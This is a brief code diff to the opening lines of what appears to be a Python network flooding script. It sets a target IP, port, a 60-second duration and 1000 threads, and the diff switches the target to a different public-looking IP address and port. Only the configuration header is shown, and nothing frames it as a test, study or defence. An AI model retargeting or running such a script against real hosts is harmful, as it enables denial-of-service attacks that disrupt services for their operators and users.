@@ -1,7 +1,7 @@
 import socket, random, threading, time, struct
 
-TARGET   = "34.0.10.20"
-PORT     = 12582
+TARGET   = "34.0.3.8"
+PORT     = 23223
 DURATION = 60
 THREADS  = 1000
 
